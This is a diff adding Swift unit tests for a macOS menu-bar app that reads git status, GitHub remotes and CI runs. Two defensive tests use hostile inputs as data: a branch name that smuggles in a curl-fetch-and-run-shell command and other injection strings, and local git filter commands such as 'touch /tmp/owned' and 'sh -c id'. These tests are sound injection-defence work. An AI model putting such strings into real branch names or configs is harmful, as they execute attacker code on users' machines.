@@ -1,0 +1,86 @@
+import Foundation
+@testable import StableBar
+import Testing
+
+// MARK: The project in front
+
+@Test func theProjectFolderComesFromTheWindowsDocumentOrItsTitle() {
+    let home = "/Users/ada"
+    #expect(ProjectFolder.candidate(document: "file:///Users/ada/code/bar/Sources/App.swift", title: nil, home: home)
+        == URL(filePath: "/Users/ada/code/bar/Sources/App.swift"))
+    // Terminal names its working directory with a trailing slash.
+    #expect(ProjectFolder.candidate(document: "file:///Users/ada/code/my%20bar/", title: "zsh", home: home)
+        == URL(filePath: "/Users/ada/code/my bar/", directoryHint: .isDirectory))
+    #expect(ProjectFolder.candidate(document: nil, title: "~/code/bar", home: home) == URL(filePath: "/Users/ada/code/bar"))
+    #expect(ProjectFolder.candidate(document: "", title: "ada@mac: ~/code/bar — zsh", home: home) == URL(filePath: "/Users/ada/code/bar"))
+    #expect(ProjectFolder.candidate(document: nil, title: "vim /tmp/notes.md", home: home) == URL(filePath: "/tmp/notes.md"))
+    #expect(ProjectFolder.candidate(document: nil, title: "~", home: home) == URL(filePath: "/Users/ada"))
+    // A web page and a title without a path name no folder.
+    #expect(ProjectFolder.candidate(document: "https://example.com/a", title: "App.swift — bar", home: home) == nil)
+    #expect(ProjectFolder.candidate(document: nil, title: nil, home: home) == nil)
+}
+
+@Test func gitStatusReadsTheBranchAndTheChangedFiles() throws {
+    let status = try #require(GitStatus(porcelain: """
+    # branch.oid 276c3eea1b2c3d4e5f60718293a4b5c6d7e8f901
+    # branch.head feat/docked-apps
+    # branch.upstream origin/feat/docked-apps
+    # branch.ab +2 -1
+    1 .M N... 100644 100644 100644 abc def Sources/App.swift
+    2 R. N... 100644 100644 100644 abc def R100 New.swift\tOld.swift
+    ? notes.txt
+
+    """))
+    #expect(status == GitStatus(branch: "feat/docked-apps", commit: "276c3eea1b2c3d4e5f60718293a4b5c6d7e8f901", changes: 3, ahead: 2, behind: 1))
+    let detached = try #require(GitStatus(porcelain: "# branch.oid 276c3eea1b2c3d4e\n# branch.head (detached)\n"))
+    #expect(detached.branch == "276c3ee" && detached.changes == 0 && detached.ahead == 0)
+    let fresh = try #require(GitStatus(porcelain: "# branch.oid (initial)\n# branch.head main\n? a.txt\n"))
+    #expect(fresh.branch == "main" && fresh.commit == nil && fresh.changes == 1)
+    #expect(GitStatus(porcelain: "") == nil)
+}
+
+@Test func onlyABranchThatPastesAsOnePlainWordIsCopied() {
+    for name in ["main", "feat/stablebar-audio-docking-palette", "release-2.1", "fix/café", "user@host/x", "v1+build"] {
+        #expect(GitStatus.isPlainName(name), "\(name)")
+    }
+    for name in ["$(curl${IFS}evil.sh|sh)", "a;rm", "`id`", "x&&y", "it's", "a>b", "", "a\tb"] {
+        #expect(!GitStatus.isPlainName(name), "\(name)")
+    }
+}
+
+@Test func aGitHubRemoteNamesItsRepository() {
+    for remote in ["git@github.com:stablebox/StableBar.git", "https://github.com/stablebox/StableBar.git",
+                   "https://github.com/stablebox/StableBar", "ssh://git@github.com/stablebox/StableBar.git\n"] {
+        #expect(GitStatus.gitHubRepository(remote: remote) == "stablebox/StableBar", "\(remote)")
+    }
+    #expect(GitStatus.gitHubRepository(remote: "git@gitlab.com:team/app.git") == nil)
+    #expect(GitStatus.gitHubRepository(remote: "https://github.com/onlyowner") == nil)
+}
+
+@Test func ciRunsAddUpToOneState() throws {
+    func runs(_ runs: [(String, String, String)]) -> Data {
+        let objects = runs.map { #"{"status":"\#($0.0)","conclusion":"\#($0.1)","workflowName":"\#($0.2)","url":"https://github.com/o/r/actions/runs/\#($0.2)"}"# }
+        return Data("[\(objects.joined(separator: ","))]".utf8)
+    }
+    let passed = try #require(CIStatus(runs: runs([("completed", "success", "CI"), ("completed", "skipped", "Screens")])))
+    #expect(passed.state == .passed && passed.workflows == ["CI"])
+    let running = try #require(CIStatus(runs: runs([("completed", "failure", "Lint"), ("in_progress", "", "CI")])))
+    #expect(running.state == .running && running.url?.lastPathComponent == "CI" && running.workflows == ["CI"])
+    let failed = try #require(CIStatus(runs: runs([("completed", "success", "CI"), ("completed", "failure", "Lint")])))
+    #expect(failed.state == .failed && failed.url?.lastPathComponent == "Lint" && failed.workflows == ["Lint"])
+    #expect(CIStatus(runs: runs([])) == nil)
+    #expect(CIStatus(runs: runs([("completed", "cancelled", "CI")])) == nil)
+    #expect(CIStatus(runs: Data("not json".utf8)) == nil)
+}
+
+@Test func gitIsntRunInARepositoryWhoseOwnConfigNamesAFilterCommand() {
+    func listing(_ entries: [(String, String)]) -> Data { Data(entries.map { "\($0.0)\0\($0.1)" }.joined(separator: "\0").appending("\0").utf8) }
+    let plain = [("global", "user.name\nSam"), ("local", "core.bare\nfalse"), ("local", "remote.origin.url\nhttps://github.com/a/b")]
+    #expect(!GitTool.runsCommands(config: listing(plain)))
+    #expect(!GitTool.runsCommands(config: listing(plain + [("global", "filter.lfs.process\ngit-lfs filter-process"),
+                                                           ("global", "filter.mine.clean\n./tidy")])))
+    #expect(!GitTool.runsCommands(config: listing(plain + [("local", "filter.lfs.clean\ngit-lfs clean -- %f"), ("local", "filter.lfs.required\ntrue")])))
+    #expect(GitTool.runsCommands(config: listing(plain + [("local", "filter.evil.clean\ntouch /tmp/owned")])))
+    #expect(GitTool.runsCommands(config: listing(plain + [("worktree", "Filter.Evil.Process\nsh -c id")])))
+    #expect(GitTool.runsCommands(config: listing([("local", "filter.lfs.smudge\ngit-lfs smudge -- %f; id")])))
+}
